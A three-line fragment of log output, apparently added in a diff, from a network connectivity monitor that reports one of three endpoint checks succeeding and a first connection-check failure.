+[2026-07-31T13:13:13Z INFO  ztl::network::connectivity_monitor] Successful endpoint checks: 1/3
+[2026-07-31T13:13:13Z WARN  ztl::network::connectivity_monitor] Connection check failed! Failure count: 1/2
+[2026-07-31T13:13:13Z INFO  ztl::network::connectivity_monitor] Connectivity status: false (was_disconnected: false)
